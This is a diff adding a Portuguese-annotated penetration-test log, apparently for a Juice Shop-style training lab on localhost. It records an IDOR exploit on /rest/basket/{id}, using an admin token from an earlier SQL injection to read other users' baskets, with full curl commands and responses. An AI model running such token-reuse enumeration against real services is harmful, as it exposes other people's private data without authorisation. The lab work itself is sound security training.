@@ -1,0 +1,84 @@
+# JS-02 — Broken Access Control / IDOR no carrinho (http://127.0.0.1:3000) — 2026-11-28 05:52:28 UTC
+# Encadeamento (Opção A): usa a sessão de admin obtida na JS-01 (SQLi).
+# Endpoint: GET /rest/basket/{id} | Categoria: Broken Access Control (A01:2021)
+# Desafio 'View Basket' (2 estrelas, confirmado no recon). Admin tem bid=1.
+# ============================================================================
+
+## CONTROLE 1 (sem token) — esperado 401 (exige autenticação)
+$ curl -s -i http://127.0.0.1:3000/rest/basket/2
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: text/html; charset=utf-8
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:52:28 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+Transfer-Encoding: chunked
+
+<html>
+  <head>
+    <meta charset='utf-8'> 
+    <title>UnauthorizedError: No Authorization header was found</title>
+    <style>* {
+  margin: 0;
+  padding: 0;
+
+
+## BASELINE (meu próprio carrinho, bid=1) — esperado 200
+$ curl -s -i http://127.0.0.1:3000/rest/basket/1 -H "Authorization: Bearer <TOKEN-admin>"
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 1994
+ETag: W/"7ca-4saKywfTQ9dObRaIFqCnVPToufI"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:52:28 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":1,"coupon":null,"UserId":1,"createdAt":"2026-11-28T04:03:15.523Z","updatedAt":"2026-11-28T04:03:15.523Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-28T04:03:15.242Z","updatedAt":"2026-11-28T04:03:15.242Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-11-28T04:03:15.579Z","updatedAt":"2026-11-28T04:03:15.579Z"}},{"id":2,"name":"Orange Juice (1000ml)","description":"Made from oranges hand-picked by Uncle Dittmeyer.","price":2.99,"deluxePrice":2.49,"image":"orange_juice.jpg","alternateImages":[{"file":"orange_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"orange_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"orange_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-28T04:03:15.242Z","updatedAt":"2026-11-28T04:03:15.242Z","deletedAt":null,"BasketItem":{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-11-28T04:03:15.580Z","updatedAt":"2026-11-28T04:03:15.580Z"}},{"id":3,"name":"Eggfruit Juice (500ml)","description":"Now with even more exotic flavour.","price":8.99,"deluxePrice":8.99,"image":"eggfruit_juice.jpg","alternateImages":[{"file":"eggfruit_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"eggfruit_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"eggfruit_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-28T04:03:15.242Z","updatedAt":"2026-11-28T04:03:15.242Z","deletedAt":null,"BasketItem":{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-11-28T04:03:15.580Z","updatedAt":"2026-11-28T04:03:15.580Z"}}]}}
+
+## ACHADO (IDOR) — carrinho de OUTRO usuário (bid=2) com o MEU token — esperado 200
+$ curl -s -i http://127.0.0.1:3000/rest/basket/2 -H "Authorization: Bearer <TOKEN-admin>"
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 793
+ETag: W/"319-G0Btziybdn31GmmdJUqvwLNmjqg"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:52:28 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":2,"coupon":null,"UserId":2,"createdAt":"2026-11-28T04:03:15.523Z","updatedAt":"2026-11-28T04:03:15.523Z","Products":[{"id":4,"name":"Raspberry Juice (1000ml)","description":"Made from blended Raspberry Pi, water and sugar.","price":4.99,"deluxePrice":4.99,"image":"raspberry_juice.jpg","alternateImages":[{"file":"raspberry_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"raspberry_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"raspberry_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-28T04:03:15.243Z","updatedAt":"2026-11-28T04:03:15.243Z","deletedAt":null,"BasketItem":{"ProductId":4,"BasketId":2,"id":4,"quantity":2,"createdAt":"2026-11-28T04:03:15.580Z","updatedAt":"2026-11-28T04:03:15.580Z"}}]}}
+
+## ACHADO (IDOR) — outro carrinho (bid=3) com o MEU token
+$ curl -s -i http://127.0.0.1:3000/rest/basket/3 -H "Authorization: Bearer <TOKEN-admin>"
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Feature-Policy: payment 'self'
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 793
+ETag: W/"319-7qsNqLkjBADg6ocPwF06w94rm0E"
+Vary: Accept-Encoding
+Date: Sat, 28 Nov 2026 05:52:28 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":3,"coupon":null,"UserId":3,"createdAt":"2026-11-28T04:03:15.523Z","updatedAt":"2026-11-28T04:03:15.523Z","Products":[{"id":4,"name":"Raspberry Juice (1000ml)","description":"Made from blended Raspberry Pi, water and sugar.","price":4.99,"deluxePrice":4.99,"image":"raspberry_juice.jpg","alternateImages":[{"file":"raspberry_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"raspberry_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"raspberry_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-11-28T04:03:15.243Z","updatedAt":"2026-11-28T04:03:15.243Z","deletedAt":null,"BasketItem":{"ProductId":4,"BasketId":3,"id":5,"quantity":1,"createdAt":"2026-11-28T04:03:15.580Z","updatedAt":"2026-11-28T04:03:15.580Z"}}]}}
+# fim 2026-11-28 05:52:28 UTC
